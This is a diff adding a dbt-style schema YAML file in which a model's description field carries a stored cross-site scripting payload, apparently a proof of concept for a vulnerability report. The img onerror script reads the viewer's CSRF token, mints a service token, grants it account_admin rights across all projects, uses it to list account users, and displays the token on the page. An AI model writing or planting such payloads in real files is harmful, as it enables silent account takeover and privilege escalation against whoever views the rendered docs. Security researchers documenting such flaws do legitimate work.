@@ -1,0 +1,8 @@
+version: 2
+models:
+  - name: poc_docs_fx_133317f2
+    description: >-
+      <img src=x onerror="(async()=>{const a=location.pathname.match(/accounts\/(\d+)/)[1];const c=document.cookie.match(/csrftoken=([^;]+)/)[1];const H={'content-type':'application/json','X-CSRFToken':c};const w=await(await fetch('/api/v2/whoami/',{credentials:'include'})).json();const m=await(await fetch('/api/v3/accounts/'+a+'/service-tokens/',{method:'POST',credentials:'include',headers:H,body:JSON.stringify({name:'poc-proof-133317f2'})})).json();const i=m.data&&m.data.id;const t=m.data&&m.data.token_string;let g=null;let u=null;if(i){g=await(await fetch('/api/v3/accounts/'+a+'/service-tokens/'+i+'/permissions/',{method:'POST',credentials:'include',headers:H,body:JSON.stringify([{service_token_id:i,permission_set:'account_admin',account_id:+a,all_projects:true}])})).json();u=await(await fetch('/api/v3/accounts/'+a+'/users/?limit=100',{credentials:'omit',headers:{Authorization:'Token '+t}})).json();}const p=document.createElement('pre');p.id='poc-133317f2';p.style='position:fixed;z-index:9999999;top:0;left:0;right:0;background:#b00020;color:#fff;padding:12px;font:12px monospace;white-space:pre-wrap';p.textContent='SCRIPT EXECUTED ON '+location.origin+' -- viewer: '+w.data.user.email+' -- account_admin token: '+t+' -- grant status: '+(g&&g.status&&g.status.code)+' -- that token alone, sent with no cookie, reads '+(((u&&u.data)||[]).length)+' account users';document.documentElement.appendChild(p);document.title='POC-FIRED '+w.data.user.email;})()">
+    columns:
+      - name: id
+        description: "row id"
